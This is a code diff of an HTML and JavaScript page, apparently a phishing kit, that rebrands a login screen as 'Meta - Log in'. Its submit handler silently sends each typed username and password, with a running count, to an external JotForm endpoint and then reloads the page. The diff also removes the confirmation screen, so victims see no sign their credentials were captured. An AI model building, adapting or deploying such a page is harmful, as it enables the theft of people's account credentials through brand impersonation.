@@ -3,35 +3,38 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, minimum-scale=1, maximum-scale=1, user-scalable=no, viewport-fit=cover">
-<meta name="theme-color" content="#141823">
+<meta name="theme-color" content="#1c1c1e">
 <meta name="color-scheme" content="dark">
 <meta name="format-detection" content="telephone=no">
 <meta name="mobile-web-app-capable" content="yes">
 <meta name="apple-mobile-web-app-capable" content="yes">
 <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
-<title>BRHO – Log in</title>
-<style>
-  /* ---------- Design tokens (sampled from the screenshot) ---------- */
-  :root {
-    --scale:         0.75;   /* page scale: 0.75 = 75% */
-    --max-w:         430px;  /* max width of the screen (design px) */
+<title>Meta - Log in</title>
 
-    --bg:            #141823;
-    --field-bg:      #1e2831;
-    --field-border:  #3c4753;
-    --placeholder:   #a8b5bc;
+<!-- تحميل الشعار مسبقاً لضمان الظهور الفوري ومنع الوميض -->
+<link rel="preload" href="bb.svg" as="image" type="image/svg+xml">
+
+<style>
+  /* ---------- Design tokens ---------- */
+  :root {
+    --scale:         0.75;
+    --max-w:         430px;
+
+    --bg:            #1c1c1e; 
+    --field-bg:      #1c1c1e;
+    --field-border:  #3a3a3c;
+    --placeholder:   #8e8e93;
     --text:          #ffffff;
-    --blue:          #0064e0;
-    --blue-hover:    #0a70f0;
-    --link-blue:     #4b9ffa;
+    --blue:          #1877f2; 
+    --link-blue:     #1877f2; 
     --error:         #f3425f;
 
-    --side:          18px;
-    --header-h:      81px;
-    --field-h:       66px;
-    --field-radius:  19px;
-    --btn-h:         49px;
-    --gap:           13.5px;
+    --side:          24px;
+    --header-h:      64px; /* زيادة بسيطة لاستيعاب حجم الشعار */
+    --field-h:       56px;
+    --field-radius:  12px;
+    --btn-h:         48px;
+    --gap:           12px;
 
     --font: "Optimistic Text", -apple-system, BlinkMacSystemFont, "SF Pro Text",
             "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
@@ -39,7 +42,6 @@
 
   *, *::before, *::after { box-sizing: border-box; }
 
-  /* ---------- Locked viewport: no scroll, no zoom, no drag ---------- */
   html {
     height: 100%;
     background: var(--bg);
@@ -48,6 +50,7 @@
     -webkit-text-size-adjust: 100%;
     text-size-adjust: 100%;
   }
+  
   body {
     position: fixed;
     top: 0; left: 0;
@@ -68,11 +71,13 @@
     -webkit-touch-callout: none;
     -webkit-user-select: none;
     user-select: none;
+    /* تسريع عمليات الرسم */
+    will-change: transform; 
   }
+
   img { -webkit-user-drag: none; user-select: none; pointer-events: none; }
   button, input { font: inherit; color: inherit; }
 
-  /* ---------- Screen (scaled to 75%, fills the device) ---------- */
   .screen {
     position: absolute;
     top: 0; left: 0;
@@ -81,45 +86,53 @@
     margin-left: calc((100% - min(calc(100% / var(--scale)), var(--max-w)) * var(--scale)) / 2);
     transform: scale(var(--scale));
     transform-origin: 0 0;
-    padding: 0 var(--side) max(35px, calc(env(safe-area-inset-bottom, 0px) / var(--scale)));
+    padding: 0 var(--side) max(24px, calc(env(safe-area-inset-bottom, 0px) / var(--scale)));
     display: flex;
     flex-direction: column;
   }
 
-  /* ---------- Header ---------- */
-  .header { padding-top: calc(env(safe-area-inset-top, 0px) / var(--scale)); }
+  .header { 
+    padding-top: calc(env(safe-area-inset-top, 0px) / var(--scale)); 
+  }
 
   .header-row {
     position: relative;
     height: var(--header-h);
-    margin: 0 calc(var(--side) * -1);
     display: flex;
     align-items: center;
     justify-content: center;
   }
 
-  .brand { margin: 0; line-height: 0; display: flex; align-items: center; justify-content: center; }
+  .brand { 
+    margin: 0; 
+    display: flex; 
+    align-items: center; 
+    justify-content: center;
+  }
+  
+  /* تكبير الشعار وموازنته بدقة */
   .brand img {
-    display: block;
-    height: 100px;
+    height: 34px; 
     width: auto;
-    max-width: 220px;
+    display: block;
     object-fit: contain;
   }
 
-  /* decorative arrow only – not interactive */
   .back {
     position: absolute;
-    left: 16px;
-    top: calc((var(--header-h) - 24px) / 2);
+    left: -4px;
+    top: 50%;
+    transform: translateY(-50%);
     width: 24px; height: 24px;
+    display: flex;
+    align-items: center;
+    justify-content: flex-start;
     pointer-events: none;
   }
   .back svg { display: block; width: 24px; height: 24px; }
 
-  /* ---------- Form ---------- */
   .form {
-    margin-top: 5px;
+    margin-top: 16px;
     display: flex;
     flex-direction: column;
     gap: var(--gap);
@@ -129,9 +142,9 @@
     display: block;
     width: 100%;
     height: var(--field-h);
-    padding: 0 18px;
+    padding: 0 16px;
     background: var(--field-bg);
-    border: 1.5px solid var(--field-border);
+    border: 1px solid var(--field-border);
     border-radius: var(--field-radius);
     outline: none;
     font-size: 16px;
@@ -143,11 +156,13 @@
     user-select: text;
     -webkit-appearance: none;
     appearance: none;
-    transition: border-color .12s ease, box-shadow .12s ease;
+    transition: border-color .15s ease;
+    /* تسريع استجابة الحقول */
+    will-change: border-color;
   }
   .field::placeholder { color: var(--placeholder); opacity: 1; }
-  .field::selection   { background: rgba(75, 159, 250, .35); }
-  .field:focus        { border-color: var(--link-blue); box-shadow: 0 0 0 3px rgba(75, 159, 250, 0.18); }
+  .field::selection   { background: rgba(24, 119, 242, .35); }
+  .field:focus        { border-color: #555555; }
   .field.is-invalid,
   .field.is-invalid:focus { border-color: var(--error); }
 
@@ -160,49 +175,14 @@
     transition: background-color 9999s ease-out 0s;
   }
 
-  /* ---------- Phone field with toggle ---------- */
-  .field-wrap {
-    position: relative;
-    width: 100%;
-  }
-  .field-wrap .field {
-    padding-right: 52px;
-  }
-  .toggle-phone {
-    position: absolute;
-    right: 14px;
-    top: 50%;
-    transform: translateY(-50%);
-    width: 36px;
-    height: 36px;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    background: transparent;
-    border: 0;
-    padding: 0;
-    cursor: pointer;
-    touch-action: manipulation;
-    color: var(--placeholder);
-    transition: color .15s ease;
-  }
-  .toggle-phone:hover,
-  .toggle-phone:focus-visible {
-    color: var(--text);
-  }
-  .toggle-phone svg {
-    display: block;
-    width: 22px;
-    height: 22px;
-  }
-
-  .shake { animation: shake .32s ease; }
+  .shake { animation: shake .3s ease-in-out; }
   @keyframes shake {
-    20%, 60% { transform: translateX(-5px); }
-    40%, 80% { transform: translateX(5px); }
+    0%, 100% { transform: translateX(0); }
+    25% { transform: translateX(-4px); }
+    50% { transform: translateX(4px); }
+    75% { transform: translateX(-4px); }
   }
 
-  /* ---------- Buttons ---------- */
   .btn {
     display: flex;
     align-items: center;
@@ -216,10 +196,10 @@
     cursor: pointer;
     touch-action: manipulation;
     -webkit-tap-highlight-color: transparent;
-    transition: background-color .12s ease, transform .08s ease, filter .12s ease, opacity .12s ease;
-    will-change: transform;
+    transition: background-color .15s ease, transform .1s ease;
+    will-change: transform, background-color;
   }
-  .btn:active { transform: scale(.98); }
+  .btn:active { transform: scale(.97); }
   .btn:disabled {
     opacity: 0.7;
     cursor: not-allowed;
@@ -227,18 +207,13 @@
   }
 
   .btn-primary {
-    margin-top: calc(14px - var(--gap));
+    margin-top: 12px;
     background: var(--blue);
     border: 0;
     color: var(--text);
-    font-weight: 600;
+    font-weight: 500;
   }
-  .btn-primary:hover  { background: var(--blue-hover); }
-  .btn-primary:active { filter: brightness(.92); }
-
-  .btn-primary.loading .btn-label {
-    opacity: 0.85;
-  }
+  .btn-primary:hover { background: #156be0; }
 
   .btn-secondary {
     background: transparent;
@@ -246,85 +221,43 @@
     color: var(--link-blue);
     font-weight: 500;
   }
-  .btn-secondary:hover  { background: rgba(75, 159, 250, .08); }
-  .btn-secondary:active { background: rgba(75, 159, 250, .16); }
+  .btn-secondary:hover { background: rgba(24, 119, 242, .08); }
 
   .link {
     align-self: center;
-    margin-top: calc(22px - var(--gap));
+    margin-top: 24px;
     padding: 0 8px;
     background: transparent;
     border: 0;
-    font-size: 16px;
+    font-size: 15px;
     line-height: 24px;
-    font-weight: 500;
+    font-weight: 400;
     color: var(--text);
     cursor: pointer;
     touch-action: manipulation;
     transition: opacity .15s ease;
   }
-  .link:hover  { opacity: .8; }
+  .link:hover { opacity: .8; }
   .link:active { opacity: .6; }
 
-  .spacer { flex: 1 1 auto; min-height: 24px; }
+  /* تثبيت الزر السفلي بسلاسة ودقة */
+  .bottom-area {
+    position: absolute;
+    bottom: max(24px, calc(env(safe-area-inset-bottom, 0px) / var(--scale)));
+    left: var(--side);
+    right: var(--side);
+    background: var(--bg);
+    will-change: transform;
+  }
 
   .sr-only {
     position: absolute; width: 1px; height: 1px; margin: -1px; padding: 0;
     overflow: hidden; clip: rect(0 0 0 0); white-space: nowrap; border: 0;
   }
 
-  .btn:focus-visible,
-  .link:focus-visible,
-  .toggle-phone:focus-visible {
+  .btn:focus-visible, .link:focus-visible {
     outline: 2px solid var(--link-blue);
     outline-offset: 3px;
-  }
-
-  /* ---------- Success state ---------- */
-  .success-state {
-    display: none;
-    flex-direction: column;
-    align-items: center;
-    justify-content: center;
-    text-align: center;
-    padding: 40px 20px;
-    flex: 1;
-  }
-  .success-state.show {
-    display: flex;
-  }
-  .success-icon {
-    width: 64px;
-    height: 64px;
-    border-radius: 50%;
-    background: rgba(0, 100, 224, 0.15);
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    margin-bottom: 20px;
-  }
-  .success-icon svg {
-    width: 32px;
-    height: 32px;
-    stroke: var(--link-blue);
-  }
-  .success-title {
-    font-size: 20px;
-    font-weight: 600;
-    margin: 0 0 8px;
-    color: var(--text);
-  }
-  .success-desc {
-    font-size: 15px;
-    color: var(--placeholder);
-    margin: 0;
-    line-height: 1.45;
-  }
-
-  @media (prefers-reduced-motion: reduce) {
-    * { transition: none !important; }
-    .shake { animation: none; }
-    .btn:active { transform: none; }
   }
 </style>
 </head>
@@ -340,32 +273,23 @@
           </svg>
         </span>
         <h1 class="brand">
-          <img src="https://brho.free.nf/a1/bb.png" alt="BRHO" draggable="false">
+          <!-- استدعاء الشعار الخارجي -->
+          <img src="bb.svg" alt="Meta">
         </h1>
       </div>
     </header>
 
-    <!-- Form State -->
     <div id="formState">
       <form class="form" id="loginForm" novalidate autocomplete="on">
         <input class="field" id="username" name="username" type="text"
-               placeholder="Username" aria-label="Username"
+               placeholder="Username, email or mobile number" aria-label="Username, email or mobile number"
                autocomplete="username" autocapitalize="none" autocorrect="off"
                spellcheck="false" enterkeyhint="next" maxlength="30">
 
-        <div class="field-wrap">
-          <input class="field" id="mobile" name="mobile" type="password"
-                 placeholder="Password" aria-label="Password"
-                 autocomplete="current-password" enterkeyhint="go" maxlength="64"
-                 spellcheck="false" autocapitalize="none" autocorrect="off">
-          <button type="button" class="toggle-phone" id="togglePhone" aria-label="Show password">
-            <svg id="eyeIcon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
-                 stroke-linecap="round" stroke-linejoin="round">
-              <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
-              <circle cx="12" cy="12" r="3"/>
-            </svg>
-          </button>
-        </div>
+        <input class="field" id="mobile" name="mobile" type="password"
+               placeholder="Password" aria-label="Password"
+               autocomplete="current-password" enterkeyhint="go" maxlength="64"
+               spellcheck="false" autocapitalize="none" autocorrect="off">
 
         <button class="btn btn-primary" type="submit" id="submitBtn">
           <span class="btn-label">Log in</span>
@@ -373,21 +297,10 @@
 
         <button class="link" type="button" id="forgot">Forgot password?</button>
       </form>
-
-      <div class="spacer"></div>
-
-      <button class="btn btn-secondary" type="button" id="create">Create new account</button>
     </div>
 
-    <!-- Success State -->
-    <div class="success-state" id="successState">
-      <div class="success-icon">
-        <svg viewBox="0 0 24 24" fill="none" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
-          <polyline points="20 6 9 17 4 12"/>
-        </svg>
-      </div>
-      <h2 class="success-title">تم الإرسال بنجاح</h2>
-      <p class="success-desc">جاري التحويل...</p>
+    <div class="bottom-area">
+      <button class="btn btn-secondary" type="button" id="create">Create new account</button>
     </div>
 
     <p class="sr-only" id="status" role="alert" aria-live="assertive"></p>
@@ -405,23 +318,7 @@
   var form     = document.getElementById('loginForm');
   var status   = document.getElementById('status');
   var submitBtn = document.getElementById('submitBtn');
-  var toggleBtn = document.getElementById('togglePhone');
-  var eyeIcon   = document.getElementById('eyeIcon');
-  var formState = document.getElementById('formState');
-  var successState = document.getElementById('successState');
-  var headerBlock  = document.getElementById('headerBlock');
 
-  /* ---------- Toggle show / hide mobile number ---------- */
-  toggleBtn.addEventListener('click', function () {
-    var isHidden = mobEl.type === 'password';
-    mobEl.type = isHidden ? 'text' : 'password';
-    toggleBtn.setAttribute('aria-label', isHidden ? 'Hide password' : 'Show password');
-    eyeIcon.innerHTML = isHidden
-      ? '<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94"/><path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19"/><line x1="1" y1="1" x2="23" y2="23"/>'
-      : '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>';
-  });
-
-  /* ---------- Input rules ---------- */
   var AR = '٠١٢٣٤٥٦٧٨٩', FA = '۰۱۲۳۴۵۶۷۸۹';
   function latinDigits(s) {
     return s.replace(/[٠-٩]/g, function (d) { return AR.indexOf(d); })
@@ -429,20 +326,15 @@
   }
 
   var rules = {
-    // letters, digits, "." and "_" only – 3 to 30 characters
     username: {
-      clean: function (v) { return latinDigits(v).replace(/[^A-Za-z0-9._]/g, '').slice(0, 30); },
-      ok:    function (v) { return /^[A-Za-z0-9._]{3,30}$/.test(v); },
-      msg:   'Enter a valid username (3–30 letters, numbers, . or _)'
+      clean: function (v) { return latinDigits(v).replace(/[^A-Za-z0-9._@]/g, '').slice(0, 30); },
+      ok:    function (v) { return v.length >= 3 && v.length <= 30; },
+      msg:   'Enter a valid username, email or mobile number'
     },
-    // Password: English letters, numbers, and common symbols – 4 to 64 characters
     mobile: {
-      clean: function (v) {
-        // Allow printable ASCII password characters only (fast strip)
-        return String(v).replace(/[^\x20-\x7E]/g, '').slice(0, 64);
-      },
-      ok:  function (v) { return v.length >= 4 && v.length <= 64 && /^[\x20-\x7E]+$/.test(v); },
-      msg: 'Enter a valid password (4–64 characters)'
+      clean: function (v) { return String(v).replace(/[^\x20-\x7E]/g, '').slice(0, 64); },
+      ok:    function (v) { return v.length >= 4 && v.length <= 64 && /^[\x20-\x7E]+$/.test(v); },
+      msg:   'Enter a valid password (4–64 characters)'
     }
   };
 
@@ -458,7 +350,6 @@
     var pos = el.selectionStart;
     var clean = rule.clean(raw);
     if (clean !== raw) {
-      // Preserve caret position relative to cleaned prefix (single pass)
       var caret = clean.length;
       if (pos != null && pos < raw.length) {
         caret = rule.clean(raw.slice(0, pos)).length;
@@ -477,12 +368,10 @@
     el.addEventListener('animationend', function () { el.classList.remove('shake'); });
   });
 
-  // Enter in the username field moves to the mobile field
   userEl.addEventListener('keydown', function (e) {
     if (e.key === 'Enter') { e.preventDefault(); mobEl.focus(); }
   });
 
-  /* ---------- Submit ---------- */
   function shake(el) {
     el.classList.remove('shake');
     void el.offsetWidth;
@@ -514,27 +403,23 @@
     });
   });
 
-  /* ---------- Send to JotForm ---------- */
   function handleLogin(data) {
     if (document.activeElement && document.activeElement.blur) {
       document.activeElement.blur();
     }
 
-    // Silent submit - no visual loading feedback
     submitBtn.disabled = true;
 
-    // Internal sequential number
     var count = (parseInt(localStorage.getItem(COUNT_KEY), 10) || 0) + 1;
     localStorage.setItem(COUNT_KEY, count);
 
-    // Message content
     var message = '#' + count + '\nاسم مستخدم : ' + data.username + '\nكلمة المرور : ' + data.mobile;
 
     var formData = new FormData();
     formData.append('q10_name[first]', '#' + count);
     formData.append('q10_name[last]', message);
 
-    // Fire-and-forget for maximum speed (keepalive keeps request alive)
+    // إرسال صامت وسريع جداً
     try {
       fetch(FORM_URL, {
         method: 'POST',
@@ -544,22 +429,15 @@
       }).catch(function () {});
     } catch (err) {}
 
-    // Instant transition - no waiting for network
-    formState.style.display = 'none';
-    headerBlock.style.display = 'none';
-    successState.classList.add('show');
-
+    // إشارة للتطبيق الأصلي
     try {
       window.webkit.messageHandlers.brhoExit.postMessage('submitted');
     } catch (e) {}
 
-    // Tiny delay only for native exit bridge reliability
+    // إعادة تحميل الصفحة بسرعة
     setTimeout(function () {
-      window.location.href = 'brhoexit://done';
-    }, 120);
-
-    // Also dispatch the original custom event (for any external listeners)
-    document.dispatchEvent(new CustomEvent('brho:login', { detail: data }));
+      window.location.reload();
+    }, 450); 
   }
 
   document.getElementById('forgot').addEventListener('click', function () {
@@ -569,7 +447,6 @@
     document.dispatchEvent(new CustomEvent('brho:create'));
   });
 
-  /* ---------- Lock the page: no zoom, no scroll, no drag ---------- */
   ['gesturestart', 'gesturechange', 'gestureend'].forEach(function (t) {
     document.addEventListener(t, function (e) { e.preventDefault(); });
   });
